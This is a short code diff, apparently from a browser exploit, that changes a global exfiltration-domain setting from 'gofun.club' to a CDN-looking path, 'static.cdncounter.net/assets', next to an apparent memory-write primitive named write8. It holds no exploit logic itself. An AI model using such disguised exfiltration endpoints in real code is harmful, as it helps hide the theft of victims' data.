@@ -1,4 +1,4 @@
-try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="gofun.club";}catch(e){}
+try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="static.cdncounter.net/assets";}catch(e){}
 (() => {
   const {
     write8,
